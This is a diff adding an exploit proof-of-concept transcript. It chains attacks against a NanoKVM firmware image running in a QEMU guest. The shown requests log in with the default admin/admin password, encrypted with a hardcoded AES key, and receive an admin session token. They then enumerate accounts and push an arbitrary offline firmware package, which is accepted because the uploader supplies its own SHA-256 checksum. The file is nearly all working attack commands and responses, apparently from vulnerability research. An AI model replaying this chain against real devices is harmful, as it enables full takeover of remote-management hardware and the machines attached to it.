@@ -1,0 +1,40 @@
+# B12-24 chain PoC transcript - 2026-12-28T11:29:37Z - target: QEMU riscv64 guest booted from nanokvm-20261217-2.5.4.img.xz (factory state, run 3)
+# command: python3 poc/nanokvm_chain_poc.py --target http://127.0.0.1:46324 --package nanokvm_9.9.9.tar.gz
+target http://127.0.0.1:46324
+$ GET /api/auth/account            (control: no session)
+< HTTP 401
+< "unauthorized"
+
+$ POST /api/auth/login admin / <random wrong password>   (control)
+< HTTP 200
+< {"code":-2,"msg":"invalid username or password","data":null}
+
+$ POST /api/auth/login {"username":"admin","password":"U2FsdGVkX1%2FdnO36N5dQJDxlWoSLydpX5LobQrjnI4A%3D"}   (password = 'admin', AES-256-CBC key 'nanokvm-sipeed-2024', URL-encoded)
+< HTTP 200
+< Set-Cookie: nano-kvm-token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidG9rZW5WZXJzaW9uIjozNDY1MjQ2NDU3MzI3NzcyMDQ0LCJzdWIiOiJhZG1pbiIsImV4cCI6MTgwMTEzNTc3OSwiaWF0IjoxNzk4NDU3Mzc5fQ.Jj8ncmB5Bs1h-UMirAnRl43Syv6mWGIYLPdi8eqcudc; Path=/; Max-Age=2678400; HttpOnly; SameSite=Strict
+< {"code":0,"msg":"success","data":null}
+
+[+] default credential admin/admin accepted, session cookie nano-kvm-token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2Vy...
+
+$ GET /api/auth/account         (Cookie: nano-kvm-token=..., session of admin/admin)
+< HTTP 200
+< {"code":0,"msg":"success","data":{"username":"admin","role":"admin","permissions":["console.view","console.control","power","medium.attach","library.read","library.write","terminal","device","network","update","mcp","tailscale","ai"]}}
+
+$ GET /api/auth/password        (Cookie: nano-kvm-token=..., session of admin/admin)
+< HTTP 200
+< {"code":0,"msg":"success","data":{"isUpdated":false}}
+
+$ GET /api/auth/users           (Cookie: nano-kvm-token=..., session of admin/admin)
+< HTTP 200
+< {"code":0,"msg":"success","data":{"users":[{"username":"admin","role":"admin","enabled":true,"permissions":["console.view","console.control","power"],"systemAccount":true}]}}
+
+$ POST /api/application/update/offline  file=nanokvm_9.9.9.tar.gz (16088429 bytes)  X-SHA256-Checksum: 0000000000000000000000000000000000000000000000000000000000000000   (control: wrong value)
+< HTTP 200
+< {"code":-1,"msg":"update failed: sha256 checksum mismatch","data":null}
+
+$ POST /api/application/update/offline  file=nanokvm_9.9.9.tar.gz (16088429 bytes)  X-SHA256-Checksum: 91b16e3c2cdd0994dcc4bc6631e20902e109d981c0f34fa79479dacb5dfa5fc9   (sha256 computed by the uploader: sha256sum nanokvm_9.9.9.tar.gz)
+< HTTP 200
+< {"code":0,"msg":"success","data":null}
+
+[poc rc=0]
+[host time 2026-12-28T11:29:52Z]
